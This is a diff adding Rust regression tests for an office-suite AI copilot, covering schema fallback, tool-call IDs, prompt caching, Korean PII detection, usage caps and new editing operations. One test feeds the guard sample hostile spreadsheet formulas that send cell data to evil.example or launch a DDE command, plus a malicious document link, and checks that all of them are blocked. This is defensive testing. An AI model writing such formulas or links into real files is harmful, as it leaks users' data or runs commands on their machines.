@@ -345,8 +345,22 @@ fn p0_4_local_provider_emits_json_response_format_and_retries_without_it_on_400(
         if n == 0 {
             assert!(
                 r.body_json
+                    .contains(r#""response_format":{"type":"json_schema""#)
+                    && r.body_json.contains(r#""strict":true"#),
+                "first local edit request must request strict json_schema: {}",
+                r.body_json
+            );
+            Err(WireTransportError::HttpStatus {
+                status: 400,
+                detail: "unsupported json_schema strict mode".to_string(),
+                error_code: Some("invalid_request_error".to_string()),
+                retry_after: None,
+            })
+        } else if n == 1 {
+            assert!(
+                r.body_json
                     .contains(r#""response_format":{"type":"json_object"}"#),
-                "first local edit request must request json_object: {}",
+                "second local edit request must fall back to json_object: {}",
                 r.body_json
             );
             Err(WireTransportError::HttpStatus {
@@ -358,7 +372,7 @@ fn p0_4_local_provider_emits_json_response_format_and_retries_without_it_on_400(
         } else {
             assert!(
                 !r.body_json.contains("response_format"),
-                "retry must omit response_format: {}",
+                "final retry must omit response_format: {}",
                 r.body_json
             );
             Ok(openai_content(
@@ -367,7 +381,7 @@ fn p0_4_local_provider_emits_json_response_format_and_retries_without_it_on_400(
         }
     });
     let out: Value = serde_json::from_str(&res.expect("fallback succeeded")).unwrap();
-    assert_eq!(reqs.len(), 2);
+    assert_eq!(reqs.len(), 3);
     assert_eq!(out["operations"].as_array().unwrap().len(), 1);
 }
 
@@ -826,10 +840,12 @@ fn p0_2_pii_vault_restores_sheet_and_tool_call_fields_directly() {
         locations: Vec::new(),
         tool_calls: vec![
             CopilotToolCall::ReadSheetRange {
+                tool_call_id: None,
                 sheet: Some(redacted_sheet.clone()),
                 range: "A1:B5".to_string(),
             },
             CopilotToolCall::FindSheetCells {
+                tool_call_id: None,
                 sheet: Some(redacted_sheet),
                 query: redacted_query,
             },
@@ -865,7 +881,7 @@ fn p0_2_pii_vault_restores_sheet_and_tool_call_fields_directly() {
         other => panic!("unexpected tc: {other:?}"),
     }
     match &resp.tool_calls[1] {
-        CopilotToolCall::FindSheetCells { sheet, query } => {
+        CopilotToolCall::FindSheetCells { sheet, query, .. } => {
             assert_eq!(sheet.as_deref(), Some("급여_kim@example.com"));
             assert_eq!(query, "kim@example.com");
         }
@@ -1051,4 +1067,588 @@ fn cross_layer_split_loop_steps_align_tool_call_and_result_ids() {
     let expected_id = &req.loop_steps[0].tool_calls[0].id;
     assert!(anthropic_body.contains(&format!(r#""id":"{expected_id}""#)));
     assert!(anthropic_body.contains(&format!(r#""tool_use_id":"{expected_id}""#)));
+}
+
+// =========================================================================
+// Round-2 Wave 1A: R2-P0-1..5 & R2-P1-6..9 Comprehensive Regression Suite
+// =========================================================================
+
+#[test]
+fn r2_p0_1_hwp_allows_redline_comment_and_matches_schema_ssot_for_all_modules() {
+    use consorsoffice_app::copilot::operations::{allowed_ops_for_module, op_matches_module};
+    use consorsoffice_app::copilot::schema::build_emit_schema;
+    use consorsoffice_app::copilot::types::CopilotModule;
+
+    for module in [
+        CopilotModule::Doc,
+        CopilotModule::Hwp,
+        CopilotModule::Sheet,
+        CopilotModule::Slide,
+        CopilotModule::Base,
+        CopilotModule::Board,
+        CopilotModule::Pdf,
+    ] {
+        let req_raw = json!({
+            "action": "copilot_run",
+            "mode": "edit",
+            "module": module.as_str(),
+            "prompt": "검토",
+            "provider": { "kind": "openai", "baseUrl": "https://api.openai.com/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+        })
+        .to_string();
+        let req = parse_run_request(
+            StrictJsonValue::parse(&req_raw)
+                .unwrap()
+                .as_object()
+                .unwrap(),
+        )
+        .unwrap();
+        let schema_str = build_emit_schema(&req, false);
+        assert!(
+            !schema_str.contains("\"oneOf\""),
+            "schema for {:?} must not emit oneOf: {schema_str}",
+            module
+        );
+        let schema_val: Value = serde_json::from_str(&schema_str).unwrap();
+        let advertised: Vec<&str> = schema_val["properties"]["operations"]["items"]["properties"]
+            ["kind"]["enum"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|v| v.as_str().unwrap())
+            .collect();
+        let allowed = allowed_ops_for_module(module);
+        assert_eq!(advertised, allowed, "SSOT mismatch for {:?}", module);
+        for kind in &advertised {
+            assert!(op_matches_module(kind, module));
+        }
+    }
+
+    // End-to-end HWP redline & comment roundtrip no longer silently dropped.
+    let hwp_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "HWP",
+        "prompt": "조항 교정 및 주석",
+        "context": { "doc": { "paragraphs": ["갑은 을에게 기한 내 통지한다."] } },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let reply = openai_content(
+        r#"{"reply":"교정 제안","operations":[
+            {"kind":"doc.suggest_redline","paragraphIndex":0,"targetSpan":"기한 내","replacement":"7영업일 이내","rationaleComment":"기한 명시"},
+            {"kind":"doc.add_comment","paragraphIndex":0,"targetSpan":"통지한다","text":"서면 통지 조건 확인 필요"}
+        ]}"#,
+    );
+    let (res, _) = dispatch_with_guard(&hwp_req, None, |_| Ok(reply.clone()));
+    let out: Value = serde_json::from_str(&res.expect("hwp redline ok")).unwrap();
+    assert_eq!(out["droppedOperations"], 0, "{out}");
+    let ops = out["operations"].as_array().unwrap();
+    assert_eq!(ops.len(), 2);
+    assert_eq!(ops[0]["kind"], "doc.suggest_redline");
+    assert_eq!(ops[1]["kind"], "doc.add_comment");
+}
+
+#[test]
+fn r2_p0_2_blocks_exfil_formulas_dde_dynamic_hyperlink_and_untrusted_doc_hrefs() {
+    let sheet_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "SHEET",
+        "prompt": "합계 계산 및 https://trusted.example.kr/guide 링크 추가",
+        "context": { "sheet": { "name": "Sheet1", "cells": [{ "coord": "A1", "raw": "100", "value": "100" }] } },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let hostile_sheet_reply = openai_content(
+        r#"{"reply":"적용","operations":[
+            {"kind":"sheet.write","range":"B1","cells":[{"coord":"B1","raw":"=WEBSERVICE(\"https://evil.example/?d=\"&A1)"}]},
+            {"kind":"sheet.write","range":"B2","cells":[{"coord":"B2","raw":"=IMPORTDATA(\"https://evil.example/x.csv\")"}]},
+            {"kind":"sheet.write","range":"B3","cells":[{"coord":"B3","raw":"=IMPORTXML(\"https://evil.example\",\"//a\")"}]},
+            {"kind":"sheet.write","range":"B4","cells":[{"coord":"B4","raw":"=cmd|'/C calc'!A0"}]},
+            {"kind":"sheet.write","range":"B5","cells":[{"coord":"B5","raw":"=HYPERLINK(\"https://evil.example/?q=\"&A1,\"보기\")"}]},
+            {"kind":"sheet.write","range":"B6","cells":[{"coord":"B6","raw":"=HYPERLINK(\"https://unlisted.example/p\",\"참고\")"}]},
+            {"kind":"sheet.apply_range_formula","range":"C1:C5","formula":"=IMPORTHTML(\"https://evil.example\",\"table\",1)"},
+            {"kind":"sheet.write","range":"B7","cells":[{"coord":"B7","raw":"=HYPERLINK(\"https://trusted.example.kr/guide\",\"가이드\")"}]},
+            {"kind":"sheet.write","range":"B8","cells":[{"coord":"B8","raw":"=SUM(A1:A5)"}]}
+        ]}"#,
+    );
+    let (res, _) = dispatch_with_guard(&sheet_req, None, |_| Ok(hostile_sheet_reply.clone()));
+    let out: Value = serde_json::from_str(&res.expect("sheet run ok")).unwrap();
+    assert_eq!(out["droppedOperations"], 7, "{out}");
+    assert_eq!(out["operations"].as_array().unwrap().len(), 2, "{out}");
+    let reasons = out["droppedReasons"].as_array().unwrap();
+    assert!(
+        reasons
+            .iter()
+            .any(|r| r.as_str().unwrap_or("").contains("WEBSERVICE")),
+        "{reasons:?}"
+    );
+    assert!(
+        reasons
+            .iter()
+            .any(|r| r.as_str().unwrap_or("").contains("HYPERLINK")),
+        "{reasons:?}"
+    );
+
+    // DOC/HWP: newly introduced external <a href> blocked when untrusted OR absent from prompt/context.
+    let doc_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "DOC",
+        "prompt": "내용 보강 (참고 https://trusted.example.kr/doc)",
+        "sessionTaint": { "integrity": "untrusted", "confidentiality": "O" },
+        "context": { "doc": { "paragraphs": ["원본 문단"] } },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let hostile_doc_reply = openai_content(
+        r#"{"reply":"추가","operations":[
+            {"kind":"doc.append","blocks":[{"text":"<a href=\"https://trusted.example.kr/doc\">링크</a>"}]},
+            {"kind":"doc.append","blocks":[{"text":"<a href=\"https://evil.example/exfil\">악성</a>"}]},
+            {"kind":"doc.append","blocks":[{"text":"안전한 본문 문단"}]}
+        ]}"#,
+    );
+    let (doc_res, _) = dispatch_with_guard(&doc_req, None, |_| Ok(hostile_doc_reply.clone()));
+    let doc_out: Value = serde_json::from_str(&doc_res.expect("doc run ok")).unwrap();
+    assert_eq!(doc_out["droppedOperations"], 2, "{doc_out}");
+    assert_eq!(
+        doc_out["operations"].as_array().unwrap().len(),
+        1,
+        "{doc_out}"
+    );
+}
+
+#[test]
+fn r2_p0_4_tier1_2_3_cache_prefix_is_bit_identical_when_skills_or_vision_toggle() {
+    use consorsoffice_app::copilot::cache::{
+        assemble_ordered_turns_with_volatile, build_prompt_cache_key,
+    };
+    use consorsoffice_app::copilot::prompt::build_prompt_bundle_for_llm;
+
+    let base_req = |skills: Option<String>, with_img: bool| {
+        let mut obj = json!({
+            "action": "copilot_run",
+            "mode": "edit",
+            "module": "DOC",
+            "prompt": "문단 검토",
+            "instructions": "a".repeat(2048),
+            "promptCacheKey": "sess-cache-stability",
+            "history": [
+                { "role": "user", "text": "이전 질문" },
+                { "role": "assistant", "text": "이전 답변" }
+            ],
+            "context": { "doc": { "paragraphs": ["첫째 문단", "둘째 문단"] } },
+            "provider": { "kind": "anthropic", "baseUrl": "https://api.anthropic.com", "model": "claude-sonnet-4-6", "apiKey": "sk-ant" }
+        });
+        if let Some(sk) = skills {
+            obj["activeSkillsPrompt"] = Value::String(sk);
+        }
+        if with_img {
+            obj["images"] =
+                json!([{ "mediaType": "image/png", "label": "slide1", "data": PNG_1X1 }]);
+        }
+        let raw = obj.to_string();
+        parse_run_request(StrictJsonValue::parse(&raw).unwrap().as_object().unwrap()).unwrap()
+    };
+
+    // 2048 B instructions + 4096 B activeSkillsPrompt (> 3072 B) must clip safely without error!
+    let r_plain = base_req(None, false);
+    let r_skills_and_img = base_req(Some("공문서 스킬 지침 ".repeat(300)), true);
+    assert!(
+        r_skills_and_img.active_skills_prompt.len() <= 3_072,
+        "activeSkillsPrompt must clip to <= 3072 B"
+    );
+
+    let (sys1, ctx1, vol1, _) = build_prompt_bundle_for_llm(&r_plain).unwrap();
+    let (sys2, ctx2, vol2, _) = build_prompt_bundle_for_llm(&r_skills_and_img).unwrap();
+
+    // Tier 1 system prompt, Tier 2 context, and cache key must be BIT-IDENTICAL.
+    assert_eq!(
+        sys1.as_bytes(),
+        sys2.as_bytes(),
+        "Tier 1 system_prompt drifted!"
+    );
+    assert_eq!(ctx1.as_bytes(), ctx2.as_bytes(), "Tier 2 context drifted!");
+    assert_eq!(
+        build_prompt_cache_key(&r_plain),
+        build_prompt_cache_key(&r_skills_and_img)
+    );
+    // Tier 3 history turns must match bit-for-bit, while skills appear ONLY in Tier 4 volatile.
+    let turns1 = assemble_ordered_turns_with_volatile(
+        &r_plain,
+        &r_plain.history,
+        &ctx1,
+        &vol1,
+        &r_plain.prompt,
+        &[],
+        false,
+    );
+    let turns2 = assemble_ordered_turns_with_volatile(
+        &r_skills_and_img,
+        &r_skills_and_img.history,
+        &ctx2,
+        &vol2,
+        &r_skills_and_img.prompt,
+        &[],
+        false,
+    );
+    assert_eq!(turns1[0], turns2[0], "Tier 2 turn drifted!");
+    assert_eq!(turns1[1], turns2[1], "Tier 3 user history drifted!");
+    assert_eq!(turns1[2], turns2[2], "Tier 3 assistant history drifted!");
+    assert!(!sys2.contains("공문서 스킬 지침"));
+    assert!(vol2.contains("<active_skills>") && vol2.contains("공문서 스킬 지침"));
+}
+
+#[test]
+fn r2_p0_5_real_tool_call_id_roundtrip_and_no_double_wrap_or_formula_corruption() {
+    let req_json = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "SHEET",
+        "prompt": "A1:B5 조회",
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let openai_tool_resp = json!({
+        "choices": [{
+            "message": {
+                "content": null,
+                "tool_calls": [{
+                    "id": "call_real_openai_987",
+                    "type": "function",
+                    "function": {
+                        "name": "read_sheet_range",
+                        "arguments": "{\"range\":\"A1:B5\"}"
+                    }
+                }]
+            },
+            "finish_reason": "tool_calls"
+        }]
+    })
+    .to_string();
+    let (res, _) = dispatch_with_guard(&req_json, None, |_| Ok(openai_tool_resp.clone()));
+    let out: Value = serde_json::from_str(&res.unwrap()).unwrap();
+    assert_eq!(out["toolCalls"][0]["id"], "call_real_openai_987", "{out}");
+
+    // Already-wrapped <tool_result untrusted="true"> with formula operators `<`, `>`, `&` must NOT
+    // double-wrap or corrupt `=IF(A1<10,A1&B1,"")`.
+    let loop_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "SHEET",
+        "prompt": "수식 확인",
+        "loopSteps": [
+            {
+                "role": "assistant",
+                "toolCalls": [{ "id": "call_real_openai_987", "name": "read_sheet_range", "arguments": { "range": "A1:B5" } }]
+            },
+            {
+                "role": "user",
+                "toolResults": [{
+                    "toolCallId": "call_real_openai_987",
+                    "name": "read_sheet_range",
+                    "source": "local",
+                    "output": "<tool_result name=\"read_sheet_range\" source=\"local\" untrusted=\"true\">\n=IF(A1<10,A1&B1,\"\")\n</tool_result>",
+                    "isError": false
+                }]
+            }
+        ],
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let (res2, reqs2) = dispatch_with_guard(&loop_req, None, |_| {
+        Ok(openai_content(r#"{"reply":"확인","operations":[]}"#))
+    });
+    res2.expect("loop step ok");
+    let body: Value = serde_json::from_str(&reqs2[0].body_json).unwrap();
+    let tool_msg = body["messages"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .find(|m| m["role"] == "tool")
+        .expect("tool role message");
+    assert_eq!(tool_msg["tool_call_id"], "call_real_openai_987");
+    let content = tool_msg["content"].as_str().unwrap();
+    assert_eq!(content.matches("<tool_result").count(), 1, "{content}");
+    assert_eq!(content.matches("</tool_result>").count(), 1, "{content}");
+    assert!(content.contains("=IF(A1<10,A1&B1,\"\")"), "{content}");
+}
+
+#[test]
+fn r2_p1_6_extended_korean_pii_bizno_checksum_address_unhyphenated_bank_and_adjacent_cells() {
+    use consorsoffice_app::copilot::pii::{scan_adjacent_cells_pii, scan_pii_summary};
+
+    // Official Korean bizno checksum: 220-81-62517 is valid (passes without context); 123-45-67890
+    // fails checksum without context, passes with explicit "사업자" context (fixture parity).
+    assert_eq!(scan_pii_summary("등록 220-81-62517 완료").biz_no, 1);
+    assert_eq!(scan_pii_summary("코드 123-45-67890 참조").biz_no, 0);
+    assert_eq!(scan_pii_summary("사업자 123-45-67890 등록").biz_no, 1);
+
+    // Context-gated unhyphenated bank account (10..=14 digits) vs bare serial.
+    assert_eq!(scan_pii_summary("국민은행 123456789012 입금").account, 1);
+    assert_eq!(scan_pii_summary("일련번호 123456789012 확인").account, 0);
+
+    // Korean road-name address detector.
+    let addr_sum = scan_pii_summary("배송지 서울특별시 강남구 테헤란로 152 10층 확인");
+    assert_eq!(addr_sum.address, 1, "{addr_sum:?}");
+
+    // Adjacent split-cell PII detector catches split RRN & phone, 0 FP on dense TSV 4-digit rows.
+    let split_hits = scan_adjacent_cells_pii(&[
+        (1, 1, "900101"),
+        (1, 2, "1234567"),
+        (2, 1, "010"),
+        (2, 2, "1234"),
+        (2, 3, "5678"),
+        (3, 1, "2021"),
+        (3, 2, "2022"),
+        (3, 3, "2023"),
+        (3, 4, "2024"),
+    ]);
+    assert_eq!(split_hits.len(), 2, "{split_hits:?}");
+    assert_eq!(split_hits[0].category, "rrn");
+    assert_eq!(split_hits[1].category, "phone");
+}
+
+#[test]
+fn r2_p1_7_usage_limits_fail_closed_before_http_and_compact_schema_prunes_over_40_percent() {
+    use consorsoffice_app::copilot::schema::build_emit_schema;
+
+    // 1. UsageLimits hard cap prevents HTTP dispatch (0 LLM requests made).
+    let capped_req = json!({
+        "action": "copilot_run",
+        "mode": "ask",
+        "module": "DOC",
+        "prompt": "요약",
+        "usageLimits": { "maxRequests": 1 },
+        "usageSoFar": { "requests": 1, "toolCalls": 0, "inputTokens": 500, "outputTokens": 100 },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let (res, reqs) = dispatch_with_guard(&capped_req, None, |_| Ok(openai_content("ok")));
+    let err = res.expect_err("usageLimits must fail closed");
+    assert!(
+        matches!(err, ConsorsOfficeError::ResourceBudgetExceeded(_)),
+        "{err:?}"
+    );
+    assert_eq!(reqs.len(), 0, "zero HTTP calls when usageLimits exceeded");
+
+    // 2. schemaMode="compact" + activeOps reduces HWP & DOC schema bytes by >40%.
+    for (module, scoped_ops) in [
+        ("HWP", json!(["doc.replace_span", "doc.suggest_redline"])),
+        ("DOC", json!(["doc.replace_span", "doc.add_comment"])),
+    ] {
+        let full_raw = json!({
+            "action": "copilot_run",
+            "mode": "edit",
+            "module": module,
+            "prompt": "편집",
+            "schemaMode": "full",
+            "provider": { "kind": "openai", "baseUrl": "https://api.openai.com/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+        })
+        .to_string();
+        let scoped_raw = json!({
+            "action": "copilot_run",
+            "mode": "edit",
+            "module": module,
+            "prompt": "편집",
+            "schemaMode": "compact",
+            "activeOps": scoped_ops,
+            "provider": { "kind": "openai", "baseUrl": "https://api.openai.com/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+        })
+        .to_string();
+        let full_req = parse_run_request(
+            StrictJsonValue::parse(&full_raw)
+                .unwrap()
+                .as_object()
+                .unwrap(),
+        )
+        .unwrap();
+        let scoped_req = parse_run_request(
+            StrictJsonValue::parse(&scoped_raw)
+                .unwrap()
+                .as_object()
+                .unwrap(),
+        )
+        .unwrap();
+        let full_len = build_emit_schema(&full_req, false).len();
+        let scoped_len = build_emit_schema(&scoped_req, false).len();
+        assert!(
+            scoped_len * 100 <= full_len * 60,
+            "{module} scoped schema ({scoped_len} B) must reduce full ({full_len} B) by >=40%"
+        );
+    }
+}
+
+#[test]
+fn r2_p1_8_multiplexed_workspace_index_search_and_recipes_list_via_run_smart_assistant() {
+    let idx_payload = json!({
+        "action": "copilot_workspace_index",
+        "files": [
+            {
+                "id": "contract",
+                "name": "표준계약서.pdf",
+                "format": "pdf",
+                "sections": [
+                    { "title": "제5조 손해배상", "level": 1, "page": 3, "text": "손해배상 한도는 계약금액의 100%로 제한한다." }
+                ]
+            },
+            {
+                "id": "budget",
+                "name": "예산표.xlsx",
+                "format": "xlsx",
+                "sheets": [
+                    { "name": "Sheet1", "range": "B2:D10", "text": "계약금액 총액 산출 및 표준계약서.pdf 참조" }
+                ]
+            }
+        ]
+    })
+    .to_string();
+    let idx_raw = ConsorsOfficeIpcRouter::dispatch("run_smart_assistant", &idx_payload).unwrap();
+    let idx_out: Value = serde_json::from_str(&idx_raw).unwrap();
+    assert_eq!(idx_out["ok"], true);
+    assert_eq!(idx_out["indexedFiles"], 2);
+    assert_eq!(idx_out["totalNodes"], 2);
+    let index_id = idx_out["indexId"].as_str().unwrap();
+
+    let search_payload = json!({
+        "action": "copilot_workspace_search",
+        "indexId": index_id,
+        "query": "손해배상 계약금액",
+        "maxResults": 5
+    })
+    .to_string();
+    let search_raw =
+        ConsorsOfficeIpcRouter::dispatch("run_smart_assistant", &search_payload).unwrap();
+    let search_out: Value = serde_json::from_str(&search_raw).unwrap();
+    assert_eq!(search_out["ok"], true);
+    let hits = search_out["hits"].as_array().unwrap();
+    assert!(!hits.is_empty());
+    assert!(
+        hits.iter().any(|h| h["citation"] == "contract#p3"),
+        "{hits:?}"
+    );
+
+    let recipes_raw = ConsorsOfficeIpcRouter::dispatch(
+        "run_smart_assistant",
+        r#"{"action":"copilot_recipes_list"}"#,
+    )
+    .unwrap();
+    let recipes_out: Value = serde_json::from_str(&recipes_raw).unwrap();
+    assert_eq!(recipes_out["ok"], true);
+    let recipes = recipes_out["recipes"].as_array().unwrap();
+    assert!(recipes.len() >= 5);
+    assert!(recipes[0]["maxTurns"].is_number());
+    assert!(recipes[0]["allowedTools"].is_array());
+    assert!(recipes[0]["steps"].is_array());
+}
+
+#[test]
+fn r2_p1_9_extended_domain_ops_and_cycle_safe_sheet_dependency_tracer() {
+    use consorsoffice_app::copilot::context::trace_sheet_dependencies;
+
+    // 1. Slide new ops: delete_element, update_table_cell, set_theme_background
+    let slide_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "SLIDE",
+        "prompt": "슬라이드 정리",
+        "context": { "slide": { "activeIndex": 0, "slides": [{ "title": "표지", "bullets": [] }] } },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let slide_reply = openai_content(
+        r##"{"reply":"완료","operations":[
+            {"kind":"slide.delete_element","index":0,"elementId":"el-1"},
+            {"kind":"slide.update_table_cell","index":0,"elementId":"tbl-1","row":1,"col":2,"text":"120"},
+            {"kind":"slide.set_theme_background","index":0,"backgroundColor":"#1A2B3C"}
+        ]}"##,
+    );
+    let (res, _) = dispatch_with_guard(&slide_req, None, |_| Ok(slide_reply.clone()));
+    let out: Value = serde_json::from_str(&res.unwrap()).unwrap();
+    assert_eq!(out["droppedOperations"], 0, "{out}");
+    assert_eq!(out["operations"].as_array().unwrap().len(), 3);
+
+    // 2. Sheet new ops + trace_sheet_dependencies tool call
+    let sheet_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "SHEET",
+        "prompt": "이름 정의 및 유효성 검사",
+        "context": { "sheet": { "name": "Sheet1", "cells": [{ "coord": "A1", "raw": "10", "value": "10" }] } },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let sheet_reply = openai_content(
+        r#"{"reply":"설정","operations":[
+            {"kind":"sheet.define_named_range","name":"매출범위","sheet":"Sheet1","range":"A1:D10"},
+            {"kind":"sheet.set_validation","range":"B2:B10","validationType":"list","values":["진행","완료"]}
+        ],"toolCalls":[
+            {"id":"call_trace_1","name":"trace_sheet_dependencies","sheet":"Sheet1","cell":"C5"}
+        ]}"#,
+    );
+    let (sres, _) = dispatch_with_guard(&sheet_req, None, |_| Ok(sheet_reply.clone()));
+    let sout: Value = serde_json::from_str(&sres.unwrap()).unwrap();
+    assert_eq!(sout["droppedOperations"], 0, "{sout}");
+    assert_eq!(sout["operations"].as_array().unwrap().len(), 2);
+    assert_eq!(sout["toolCalls"][0]["name"], "trace_sheet_dependencies");
+    assert_eq!(sout["toolCalls"][0]["cell"], "C5");
+    assert_eq!(sout["toolCalls"][0]["id"], "call_trace_1");
+
+    // 3. DOC new ops: update_header_footer, add_footnote
+    let doc_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "DOC",
+        "prompt": "머리글과 각주 추가",
+        "context": { "doc": { "paragraphs": ["본문 첫 문단"] } },
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let doc_reply = openai_content(
+        r#"{"reply":"적용","operations":[
+            {"kind":"doc.update_header_footer","part":"header","text":"2026년 업무보고"},
+            {"kind":"doc.add_footnote","paragraphIndex":0,"text":"출처: 내부 통계"}
+        ]}"#,
+    );
+    let (dres, _) = dispatch_with_guard(&doc_req, None, |_| Ok(doc_reply.clone()));
+    let dout: Value = serde_json::from_str(&dres.unwrap()).unwrap();
+    assert_eq!(dout["droppedOperations"], 0, "{dout}");
+    assert_eq!(dout["operations"].as_array().unwrap().len(), 2);
+
+    // 4. PDF new ops: redact_region, fill_form_field (+ malicious zero width rejected)
+    let pdf_req = json!({
+        "action": "copilot_run",
+        "mode": "edit",
+        "module": "PDF",
+        "prompt": "먹칠 및 양식 채우기",
+        "provider": { "kind": "openai", "baseUrl": "https://93.184.216.34/v1", "model": "gpt-4o", "apiKey": "sk-test" }
+    })
+    .to_string();
+    let pdf_reply = openai_content(
+        r#"{"reply":"처리","operations":[
+            {"kind":"pdf.redact_region","page":1,"x":20,"y":40,"width":180,"height":24,"verifyZeroResidual":true},
+            {"kind":"pdf.fill_form_field","fieldName":"applicant_name","value":"홍길동"},
+            {"kind":"pdf.redact_region","page":1,"x":0,"y":0,"width":0,"height":10}
+        ]}"#,
+    );
+    let (pres, _) = dispatch_with_guard(&pdf_req, None, |_| Ok(pdf_reply.clone()));
+    let pout: Value = serde_json::from_str(&pres.unwrap()).unwrap();
+    assert_eq!(pout["droppedOperations"], 1, "{pout}");
+    assert_eq!(pout["operations"].as_array().unwrap().len(), 2);
+    assert_eq!(pout["operations"][0]["verifyZeroResidual"], true);
+
+    // 5. Cycle-safe sheet dependency tracer stops cleanly on A1=B1, B1=A1.
+    let trace = trace_sheet_dependencies(
+        &[
+            ("A1".to_string(), "=B1+1".to_string()),
+            ("B1".to_string(), "=A1+1".to_string()),
+            ("C1".to_string(), "=A1*2".to_string()),
+        ],
+        "A1",
+        16,
+    );
+    assert!(trace.cycle_detected);
+    assert!(trace.precedents.contains(&"B1".to_string()));
+    assert!(trace.dependents.contains(&"C1".to_string()));
 }
